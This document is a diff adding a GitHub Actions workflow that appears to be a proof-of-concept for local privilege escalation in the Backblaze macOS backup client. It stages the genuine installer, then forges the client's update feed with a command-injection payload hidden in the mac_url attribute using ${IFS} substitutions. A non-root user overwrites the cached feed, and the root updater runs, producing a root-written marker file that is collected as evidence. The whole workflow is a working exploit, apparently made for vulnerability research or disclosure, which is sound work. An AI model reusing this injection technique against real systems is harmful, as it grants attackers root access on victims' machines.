@@ -1,0 +1,149 @@
+name: issue5-macos-launchd-lpe
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  test:
+    runs-on: macos-15-intel
+    timeout-minutes: 30
+    steps:
+      - name: Diagnostics
+        run: |
+          sw_vers
+          uname -a
+          id
+          sudo -n id
+          cat /etc/hosts
+
+      - name: Stage genuine payload + fix ownership root:wheel
+        run: |
+          set -euo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          rm -rf "$WORK"
+          mkdir -p "$WORK/pkg" "$WORK/work"
+          cd "$WORK"
+          curl -fL --retry 3 -o bzinstall-mac-10.0.4.1082.zip "https://ca000.backblaze.com/api/install_backblaze?file=bzinstall-mac-10.0.4.1082.zip"
+          shasum -a 256 bzinstall-mac-10.0.4.1082.zip | tee zip.sha256
+          unzip -q -o bzinstall-mac-10.0.4.1082.zip -d pkg
+          pkgutil --expand-full "pkg/bzdoinstall.app/Contents/Resources/modernPayload.pkg" "$WORK/expanded"
+          BZT="$(find "$WORK/expanded" -type f -name bztransmit | head -1)"
+          shasum -a 256 "$BZT"
+          PAYLOAD="$(find "$WORK/expanded" -type d -name Payload | head -1)"
+          sudo ditto "$PAYLOAD" /
+          sudo chown -R root:wheel /Applications/Backblaze.app /Library/Backblaze.bzpkg /Library/LaunchDaemons/com.backblaze.bzserv.plist 2>/dev/null || true
+          sudo chmod 644 /Library/LaunchDaemons/com.backblaze.bzserv.plist
+          plutil -lint /Library/LaunchDaemons/com.backblaze.bzserv.plist || true
+          ls -la /Library/LaunchDaemons/com.backblaze.bzserv.plist /Applications/Backblaze.app/Contents/MacOS/bzserv
+          sudo mkdir -p /Library/Backblaze.bzpkg/bzdata/bzupdates \
+            /Library/Backblaze.bzpkg/bzdata/bzfilelists \
+            /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit \
+            /Library/Backblaze.bzpkg/bzdata/bzbackup/bzdatacenter/bz_sent \
+            /Library/Backblaze.bzpkg/bzdata/bzbackup/bzdatacenter/bz_received \
+            /Library/Backblaze.bzpkg/bzdata/bzrestore \
+            /Library/Backblaze.bzpkg/bzupdates
+          sudo cp "$BZT" /Library/Backblaze.bzpkg/bztransmit
+          sudo chmod 755 /Library/Backblaze.bzpkg/bztransmit
+          sudo rm -f /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          sudo xattr -dr com.apple.quarantine /Library/Backblaze.bzpkg 2>/dev/null || true
+          echo "stage done"
+
+      - name: A. local non-root cache write -> root shell (no MITM)
+        run: |
+          set -uo pipefail
+          set +e
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK"
+          curl -sS -o live-now.xml "https://ca000.backblaze.com/api/clientversion.xml"
+          shasum -a 256 live-now.xml
+          echo "=== 1. live fetch to create cache file with bztransmit-chosen mode ==="
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -fetchclientversionxml > fetch-live.log 2>&1
+          echo "fetch-live rc=$?"
+          sudo ls -la /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1
+          sudo stat -f 'cache mode=%Sp owner=%Su group=%Sg' /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+
+          echo "=== 2. forge feed + non-root overwrite of cache (no sudo) ==="
+          python3 - <<'PY'
+          import pathlib, re
+          s = pathlib.Path("live-now.xml").read_text()
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#$(cd${IFS}..;id&gt;bzproof;cd${IFS}bzupdates;ln${IFS}-s${IFS}*.zip${IFS}x#o.zip;echo${IFS}o).zip'
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
+          pathlib.Path("forged-clientversion.xml").write_text(s2)
+          assert 'mac_version="99.0.0.1"' in s2
+          print("forged written")
+          PY
+          shasum -a 256 forged-clientversion.xml | tee forged.sha256
+          echo "whoami=$(id -un) uid=$(id -u)"
+          cp forged-clientversion.xml /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          echo "nonroot cp rc=$?"
+          shasum -a 256 /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          sudo cmp -s /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml forged-clientversion.xml && echo "NONROOT_CACHE_MATCH=YES" || echo "NONROOT_CACHE_MATCH=NO"
+
+          echo "=== 3. root bztransmit downloadauto on non-root-written cache ==="
+          cd "$WORK/work"
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -downloadautoupdateifappropriate > download.log 2>&1
+          echo "download rc=$?"
+          if [ -f /Library/Backblaze.bzpkg/bzproof ]; then
+            sudo stat -f 'uid=%u gid=%g size=%z mode=%Sp' /Library/Backblaze.bzpkg/bzproof | tee marker_stat.txt
+            sudo cat /Library/Backblaze.bzpkg/bzproof | tee marker_content.txt
+            sudo shasum -a 256 /Library/Backblaze.bzpkg/bzproof | tee marker_sha256.txt
+            sudo cp /Library/Backblaze.bzpkg/bzproof "$WORK/bzproof_copy"
+          else
+            echo "NO MARKER"
+          fi
+          echo "--- bztransmit logs grep ---"
+          sudo sh -c 'for f in /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/*.log; do echo "=== $f"; cat "$f"; done' > "$WORK/bztransmit_logs_lpe.txt" 2>&1 || true
+          grep -nE 'using auto-update ver|BzDittoExtract|Running command|using binary from|not valid|Normal return' "$WORK/bztransmit_logs_lpe.txt" | tail -20
+
+      - name: B. launchctl bootstrap real bzserv LaunchDaemon
+        run: |
+          set -uo pipefail
+          set +e
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK"
+          echo "=== launchctl bootstrap ==="
+          sudo launchctl bootout system/com.backblaze.bzserv 2>/dev/null || true
+          sudo launchctl bootstrap system /Library/LaunchDaemons/com.backblaze.bzserv.plist 2>&1
+          echo "bootstrap rc=$?"
+          sleep 3
+          sudo launchctl print system/com.backblaze.bzserv 2>&1 | head -60
+          ps aux | grep -E 'bzserv|bztransmit' | grep -v grep || true
+          echo "=== wait 45s for bzserv activity ==="
+          LINES_BEFORE=$(wc -l < /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/bztransmit15.log 2>/dev/null || echo 0)
+          sleep 45
+          ps aux | grep -E 'bzserv|bztransmit' | grep -v grep || true
+          echo "transmit log lines before=$LINES_BEFORE after=$(wc -l < /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/bztransmit15.log 2>/dev/null || echo 0)"
+          sudo find /Library/Backblaze.bzpkg/bzdata/bzlogs -maxdepth 3 -type f 2>/dev/null | head -20
+          echo "--- any bzserv logs ---"
+          sudo sh -c 'for f in /Library/Backblaze.bzpkg/bzdata/bzlogs/bzserv/*.log /Library/Logs/Backblaze*/*.log /Library/Logs/Backblaze*; do [ -f "$f" ] && { echo "=== $f"; tail -80 "$f"; }; done' 2>&1 | head -200 || true
+          echo "--- last 20 lines transmit log ---"
+          tail -20 /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/bztransmit15.log 2>&1 || true
+          echo "--- launchctl print tail ---"
+          sudo launchctl print system/com.backblaze.bzserv 2>&1 | tail -20
+          echo "--- if bootstrap failed try legacy load ---"
+          sudo launchctl load -w /Library/LaunchDaemons/com.backblaze.bzserv.plist 2>&1
+          echo "load rc=$?"
+          sleep 2
+          ps aux | grep -E 'bzserv|bztransmit' | grep -v grep || true
+          sudo launchctl list 2>&1 | grep -i backblaze || true
+          echo "--- transmit log tail after load ---"
+          tail -25 /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/bztransmit15.log 2>&1 || true
+
+      - name: Upload artifacts
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: issue5-macos-launchd-lpe-evidence
+          path: |
+            ${{ runner.temp }}/issue5/*.xml
+            ${{ runner.temp }}/issue5/*.sha256
+            ${{ runner.temp }}/issue5/*.log
+            ${{ runner.temp }}/issue5/bztransmit_logs_lpe.txt
+            ${{ runner.temp }}/issue5/marker_stat.txt
+            ${{ runner.temp }}/issue5/marker_content.txt
+            ${{ runner.temp }}/issue5/marker_sha256.txt
+            ${{ runner.temp }}/issue5/bzproof_copy
